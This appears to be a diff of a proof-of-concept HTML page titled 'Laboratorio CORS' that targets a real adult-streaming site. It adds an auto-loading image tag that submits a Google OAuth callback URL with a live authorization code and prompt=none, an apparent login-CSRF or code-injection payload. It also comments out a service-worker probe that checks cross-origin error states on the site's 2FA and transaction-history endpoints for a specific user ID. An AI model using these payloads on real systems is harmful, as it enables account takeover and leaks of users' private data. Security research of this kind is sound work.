@@ -4,13 +4,12 @@
   <meta charset="UTF-8">
   <title>Laboratorio CORS</title>
 </head>
-
 <body>
 
-  <h1 id="2fa_result">Comprobando...</h1>
-  <h1 id="t_history_results">Comprobando</h1>
+  <img src="https://stripchat.com/googleAuthorization.html?iss=https://accounts.google.com&code=4/0Abco6Uk6lqhhomKYH-BQn01rlKo3KcmBbPAVdyiZT1NkZxoIepmUOrXlBO-cp3WG6dVS0A&scope=email+https://www.googleapis.com/auth/userinfo.email+openid&authuser=1&prompt=none">
 
-  <script type="module">
+  
+<!--  <script type="module">
       // Install service worker and wait until ready
       await navigator.serviceWorker.register("/POC/sw.js");
       (await navigator.serviceWorker.ready).active.postMessage("CLAIM");
@@ -36,7 +35,7 @@
       const THistory = await probeError("https://stripchat.com/api/front/users/249659168/transactions?from=2026-11-01T07%3A00%3A00Z&until=2026-11-15T02%3A59%3A26Z&limit=100&offset=0");
       document.getElementById("2fa_result").textContent = twofa ? "true" : "false";
       document.getElementById("t_history_results").textContent = THistory ? "true" : "false";    
-  </script>
+  </script> -->
 
 </body>
 </html>
